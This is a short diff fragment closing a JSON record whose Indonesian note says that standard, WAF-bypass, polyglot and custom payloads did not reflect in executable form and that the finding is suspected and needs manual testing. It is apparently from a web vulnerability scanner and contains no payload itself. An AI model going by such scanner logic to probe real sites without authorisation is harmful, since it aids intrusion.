+      "note": "payload standar+bypass/polyglot/custom tidak terefleksi executable (filter/WAF/encoding) — SUSPECTED, uji manual"
+    }
+  ]
+}
